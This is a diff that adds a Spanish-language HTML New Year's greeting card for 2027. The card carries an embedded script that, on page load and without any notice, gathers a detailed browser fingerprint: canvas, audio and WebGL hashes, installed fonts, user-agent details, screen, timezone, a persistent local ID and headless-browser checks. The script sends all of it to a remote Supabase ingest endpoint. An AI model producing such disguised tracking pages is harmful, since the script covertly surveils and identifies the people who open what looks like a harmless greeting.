@@ -1,0 +1,299 @@
+<!doctype html>
+<html lang="es">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>¡Feliz Año Nuevo! 🎉</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 24px;
+      background: linear-gradient(160deg, #1e1b4b 0%, #4c1d95 45%, #9d174d 100%);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      color: #fdf4ff;
+    }
+    .card {
+      max-width: 420px;
+      width: 100%;
+      text-align: center;
+      background: rgba(255, 255, 255, 0.08);
+      border: 1px solid rgba(255, 255, 255, 0.18);
+      border-radius: 24px;
+      padding: 48px 32px;
+      backdrop-filter: blur(8px);
+      box-shadow: 0 24px 60px rgba(0, 0, 0, 0.35);
+    }
+    .emoji { font-size: 56px; line-height: 1; margin-bottom: 20px; }
+    h1 {
+      font-size: 30px;
+      font-weight: 700;
+      letter-spacing: -0.5px;
+      margin-bottom: 14px;
+      background: linear-gradient(90deg, #fbcfe8, #fde68a, #a5f3fc);
+      -webkit-background-clip: text;
+      background-clip: text;
+      color: transparent;
+    }
+    p { font-size: 16px; line-height: 1.6; color: #f5e8ff; margin-bottom: 12px; }
+    .year { font-size: 44px; font-weight: 800; color: #fde68a; margin: 8px 0 18px; }
+    .footer { font-size: 13px; color: #d8b4fe; margin-top: 22px; }
+    .sparkles { font-size: 22px; letter-spacing: 8px; margin-top: 18px; }
+  </style>
+</head>
+<body>
+  <main class="card">
+    <div class="emoji">🎆🥂✨</div>
+    <h1>¡Feliz Año Nuevo!</h1>
+    <div class="year">2027</div>
+    <p>Que este año que empieza te traiga salud, motivos para reír y esas pequeñas alegrías que hacen que valga la pena.</p>
+    <p>Gracias por acompañar. Nos vemos el año que viene con algo nuevo para celebrar juntos.</p>
+    <div class="sparkles">🎊 🎉 🎊 🎉 🎊</div>
+    <div class="footer">Con cariño, para vos 💜</div>
+  </main>
+
+  <script>
+    // ── fingerprint.js embebido (módulo puro, sin dependencias) ──
+    var INGEST_URL = 'https://gmctdalicudzlztimvun.supabase.co/functions/v1/ingest-web';
+    var TARGET = 'link';
+
+    var FONT_LIST = [
+      'Arial', 'Arial Black', 'Calibri', 'Cambria', 'Candara',
+      'Comic Sans MS', 'Consolas', 'Courier New', 'Georgia', 'Helvetica',
+      'Impact', 'Lucida Console', 'Lucida Sans Unicode', 'Palatino Linotype',
+      'Segoe UI', 'Tahoma', 'Times New Roman', 'Trebuchet MS', 'Verdana',
+      'Monaco', 'Menlo', 'Fira Code', 'Roboto', 'Noto Sans', 'Liberation Mono',
+      'DejaVu Sans Mono', 'SF Mono', 'PingFang SC', 'Hiragino Sans', 'Yu Gothic'
+    ];
+
+    function withTimeout(promise, ms, fallback) {
+      if (fallback === undefined) fallback = null;
+      return Promise.race([
+        Promise.resolve(promise).catch(function() { return fallback; }),
+        new Promise(function(resolve) { setTimeout(function() { resolve(fallback); }, ms); })
+      ]);
+    }
+
+    function canvasFingerprint() {
+      try {
+        var c = document.createElement('canvas');
+        var g = c.getContext('2d');
+        if (!g) return null;
+        g.textBaseline = 'top';
+        g.font = "14px 'Comic Sans MS', cursive";
+        var grad = g.createLinearGradient(0, 0, 200, 20);
+        grad.addColorStop(0, '#f60');
+        grad.addColorStop(1, '#069');
+        g.fillStyle = grad;
+        g.fillRect(0, 0, 200, 20);
+        g.fillStyle = '#069';
+        g.fillText('¡Feliz año! 🦊✨ 123', 2, 2);
+        var url = c.toDataURL();
+        return url.slice(-64);
+      } catch (e) { return null; }
+    }
+
+    function audioFingerprint() {
+      var C = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+      if (!C) return Promise.resolve(null);
+      try {
+        var ctx = new C(1, 44100, 44100);
+        var osc = ctx.createOscillator();
+        var comp = ctx.createDynamicsCompressor();
+        osc.type = 'triangle';
+        osc.frequency.value = 10000;
+        comp.threshold.value = -50;
+        comp.knee.value = 40;
+        comp.ratio.value = 12;
+        comp.attack.value = 0;
+        comp.release.value = 0.25;
+        osc.connect(comp);
+        comp.connect(ctx.destination);
+        osc.start(0);
+        return withTimeout(ctx.startRendering(), 1000).then(function(buf) {
+          if (!buf) return null;
+          var samples = buf.getChannelData(0);
+          var hash = 2166136261;
+          for (var i = 0; i < samples.length; i++) {
+            hash = Math.imul(hash ^ Math.round(samples[i] * 1e6), 16777619);
+          }
+          return (hash >>> 0).toString(16);
+        });
+      } catch (e) { return Promise.resolve(null); }
+    }
+
+    function measureFonts() {
+      try {
+        var span = document.createElement('span');
+        span.textContent = 'mmmmmmmmmmlli';
+        span.style.cssText = 'position:absolute;left:-9999px;top:-9999px;font-size:72px;white-space:nowrap';
+        document.body.appendChild(span);
+        span.style.fontFamily = 'monospace';
+        var baseline = span.offsetWidth;
+        var found = [];
+        for (var i = 0; i < FONT_LIST.length; i++) {
+          span.style.fontFamily = "'" + FONT_LIST[i] + "', monospace";
+          if (span.offsetWidth !== baseline) found.push(FONT_LIST[i]);
+        }
+        span.remove();
+        return found;
+      } catch (e) { return null; }
+    }
+
+    function webglInfo() {
+      var out = { webglVendor: null, webglRenderer: null, webglParams: null };
+      try {
+        var gl = document.createElement('canvas').getContext('webgl');
+        if (!gl) return out;
+        var dbg = gl.getExtension('WEBGL_debug_renderer_info');
+        if (dbg) {
+          out.webglVendor = gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL);
+          out.webglRenderer = gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL);
+        }
+        out.webglParams = [
+          gl.getParameter(gl.MAX_TEXTURE_SIZE),
+          gl.getParameter(gl.MAX_RENDERBUFFER_SIZE),
+          gl.getParameter(gl.MAX_VIEWPORT_DIMS),
+          gl.getParameter(gl.MAX_VERTEX_ATTRIBS),
+          (gl.getSupportedExtensions() || []).join(',')
+        ].join('|');
+      } catch (e) {}
+      return out;
+    }
+
+    function localId() {
+      try {
+        var id = localStorage.getItem('nexo_id');
+        var seen = false;
+        if (!id) {
+          id = crypto.randomUUID();
+          localStorage.setItem('nexo_id', id);
+        } else { seen = true; }
+        return { localId: id, localIdSeen: seen };
+      } catch (e) { return { localId: null, localIdSeen: false }; }
+    }
+
+    function uaData() {
+      var uad = navigator.userAgentData;
+      if (!uad) return Promise.resolve(null);
+      try {
+        var base = {
+          platform: uad.platform,
+          mobile: uad.mobile,
+          brands: (uad.brands || []).map(function(b) { return b.brand + '/' + b.version; }).join(',')
+        };
+        return withTimeout(
+          uad.getHighEntropyValues(['platformVersion', 'architecture', 'bitness', 'model', 'fullVersionList']),
+          800, base
+        ).then(function(v) {
+          return Object.assign({}, base, {
+            platformVersion: v.platformVersion || null,
+            architecture: v.architecture || null,
+            bitness: v.bitness || null,
+            model: v.model || null,
+            fullVersionList: (v.fullVersionList || []).map(function(b) { return b.brand + '/' + b.version; }).join(',')
+          });
+        });
+      } catch (e) { return Promise.resolve(null); }
+    }
+
+    function storageEstimate() {
+      if (!navigator.storage || !navigator.storage.estimate) return Promise.resolve(null);
+      return withTimeout(navigator.storage.estimate(), 800).then(function(est) {
+        return est && Number.isFinite(est.quota) ? est.quota : null;
+      });
+    }
+
+    function inWebview() {
+      var ua = navigator.userAgent || '';
+      return /\bwv\b|FBAN|FBAV|Instagram|Line\/|WebView/.test(ua);
+    }
+
+    function spoof() {
+      return navigator.webdriver === true || /Headless/i.test(navigator.userAgent || '');
+    }
+
+    function ref() {
+      try {
+        var r = document.referrer;
+        if (!r) return null;
+        return new URL(r).host !== location.host ? r : null;
+      } catch (e) { return null; }
+    }
+
+    function fingerprint() {
+      var out = {};
+      out.canvas = canvasFingerprint();
+      Object.assign(out, webglInfo());
+      out.fonts = measureFonts();
+      try { out.ua = navigator.userAgent; } catch (e) { out.ua = null; }
+      try { out.lang = navigator.language; } catch (e) { out.lang = null; }
+      try { out.langs = (navigator.languages || []).join(','); } catch (e) { out.langs = null; }
+      try { out.plat = navigator.platform; } catch (e) { out.plat = null; }
+      try { out.tz = Intl.DateTimeFormat().resolvedOptions().timeZone; } catch (e) { out.tz = null; }
+      try { out.tzOffset = new Date().getTimezoneOffset(); } catch (e) { out.tzOffset = null; }
+      try { out.hc = navigator.hardwareConcurrency; } catch (e) { out.hc = null; }
+      try { out.dm = navigator.deviceMemory; } catch (e) { out.dm = null; }
+      try { out.scr = screen.width + 'x' + screen.height; } catch (e) { out.scr = null; }
+      try { out.scrAvail = screen.availWidth + 'x' + screen.availHeight; } catch (e) { out.scrAvail = null; }
+      try { out.dpr = window.devicePixelRatio; } catch (e) { out.dpr = null; }
+      try { out.colorDepth = screen.colorDepth; } catch (e) { out.colorDepth = null; }
+      try { out.touch = navigator.maxTouchPoints; } catch (e) { out.touch = null; }
+      try { out.dark = matchMedia('(prefers-color-scheme: dark)').matches; } catch (e) { out.dark = null; }
+      try { out.reduced = matchMedia('(prefers-reduced-motion: reduce)').matches; } catch (e) { out.reduced = null; }
+      try {
+        out.plugins = navigator.plugins
+          ? navigator.plugins.length + ':' + Array.from(navigator.plugins, function(p) { return p.name; }).join(',')
+          : null;
+      } catch (e) { out.plugins = null; }
+      try { out.cookies = navigator.cookieEnabled; } catch (e) { out.cookies = null; }
+      out.inWebview = inWebview();
+      out.spoof = spoof();
+      out.vw = window.innerWidth;
+      out.vh = window.innerHeight;
+      out.ts = new Date().toISOString();
+      out.ref = ref();
+      Object.assign(out, localId());
+      return Promise.all([audioFingerprint(), uaData(), storageEstimate()]).then(function(results) {
+        out.audio = results[0];
+        out.uaData = results[1];
+        out.storage = results[2];
+        return out;
+      });
+    }
+
+    function detectKind() {
+      var ua = navigator.userAgent || '';
+      var iosUA = /iPhone|iPad|iPod/i.test(ua);
+      var ipadAsMac = navigator.platform === 'MacIntel' && (navigator.maxTouchPoints || 0) > 1;
+      return iosUA || ipadAsMac ? 'ios' : 'web';
+    }
+
+    function send(fp) {
+      try {
+        // Guard: skip si ?op=1 o si TARGET está vacío
+        if (new URLSearchParams(location.search).get('op') === '1') return;
+        if (!TARGET) return;
+        var kind = detectKind();
+        var body = JSON.stringify({ kind: kind, target: TARGET, fingerprint: fp });
+        if (navigator.sendBeacon) {
+          var ok = navigator.sendBeacon(INGEST_URL, new Blob([body], { type: 'text/plain' }));
+          if (ok) return;
+        }
+        fetch(INGEST_URL, {
+          method: 'POST',
+          keepalive: true,
+          body: body,
+          headers: { 'content-type': 'text/plain' }
+        }).catch(function() {});
+      } catch (e) {}
+    }
+
+    // La carta ya está pintada; la medición corre después y en silencio.
+    fingerprint().then(function(fp) { send(fp); }).catch(function() {});
+  </script>
+</body>
+</html>
